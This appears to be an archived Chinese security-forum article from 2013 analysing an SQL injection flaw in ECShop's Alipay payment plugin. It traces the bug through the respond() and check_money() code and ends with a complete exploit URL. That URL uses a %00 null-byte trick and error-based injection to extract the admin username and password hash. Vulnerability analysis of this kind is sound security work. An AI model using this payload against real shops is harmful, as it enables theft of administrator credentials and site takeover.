@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ecshop 最新注入0day分析报告 2013-02-20</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ecshop 最新注入0day分析报告 2013-02-20</h1>
+
+<div class="meta">
+
+作者：value
+
+<br>
+
+发布时间：2013-02-20 16:58:48
+
+<br>
+
+浏览：5800
+
+&nbsp;&nbsp;
+
+评论：27
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ecshop 最新注入0day分析报告 2013-02-20</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-02-20 16:58:48</span>
+<span class="meta_comments"><a href="articles-22072.html#comments">27</a></span>
+                        <span class="meta_author"><a href="members-profile-6106.html" title="value" rel="author" class="article-meta-data"><i class="fa fa-user"></i>value</a></span>
+                        <span class="meta_eyes">5800</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">感謝Seay投递 <br>
+漏洞作者：360<br>
+漏洞分析：Seay<br>
+博客：<a href="https://www.t00ls.com/" target="_blank">www.cnseay.com</a> <br>
+<br>
+今天习惯性的到处逛，看看文章。看到了360爆的一个ecshop 支付宝支付插件的注入漏洞，照例的分析下，360的团队还是挺赞的。 <br>
+由于漏洞源于ecshop的支付宝支付插件，所有利用前提是站点安装此插件，利用不受GPC影响。 <br>
+漏洞核心代码在\includes\modules\payment\alipay.php 文件 respond()函数，第215行。 <br>
+<br>
+function respond()<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!empty($_POST))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;foreach($_POST as $key =&gt; $data)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $_GET[$key] = $data;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payment&nbsp;&nbsp;= get_payment($_GET['code']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$seller_email = rawurldecode($_GET['seller_email']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$order_sn = str_replace($_GET['subject'], '', $_GET['out_trade_no']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$order_sn = trim($order_sn);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* 检查支付的金额是否相符 */<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!check_money($order_sn, $_GET['total_fee']))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp; /*----省略----*/<br>
+<br>
+$order_sn变量由str_replace($_GET['subject'], ”, $_GET['out_trade_no']);控制，我们可以通过$_GET['subject']参数来替换掉$_GET['out_trade_no']参数里面的绊脚石。 <br>
+最终$order_sn被带入check_money()函数。我们跟进看一下 <br>
+在include\lib_payment.php文件中109行. <br>
+<br>
+function check_money($log_id, $money)<br>
+{<br>
+&nbsp; &nbsp; $sql = 'SELECT order_amount FROM ' . $GLOBALS['ecs']-&gt;table('pay_log') .<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;" WHERE log_id = '$log_id'";<br>
+&nbsp; &nbsp; $amount = $GLOBALS['db']-&gt;getOne($sql);<br>
+&nbsp; &nbsp; if ($money == $amount)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp; /*----省略----*/<br>
+<br>
+此处就是漏洞现场。原来的$order_sn被带入了数据库。 <br>
+利用实践： <br>
+首先我们要通过str_replace来达到我们想要的效果，%00是截断符，即也为NULL，NULL值是与0相等的， <br>
+测试代码 <br>
+<br>
+&lt;?php<br>
+$a=addslashes($_GET['a']);<br>
+$b=addslashes($_GET['b']);<br>
+print_r($a.'&lt;br /&gt;');<br>
+print_r($b.'&lt;br /&gt;');<br>
+print_r(str_replace($a,'',$b));<br>
+?&gt;<br>
+效果图： <br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+调用respond()函数的文件是respond.php，所以要在respond.php文件利用。 <br>
+最终利用EXP： <br>
+<br>
+http://localhost/ecshop/respond.php?code=alipay&amp;subject=0&amp;out_trade_no=%00' and (select * from (select count(*),concat(floor(rand(0)*2),(select concat(user_name,password) from ecs_admin_user limit 1))a from information_schema.tables group by a)b) -- By seay</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6106.html"><span>value</span></a><span class="posts">7篇文章</span><span class="posts">24篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
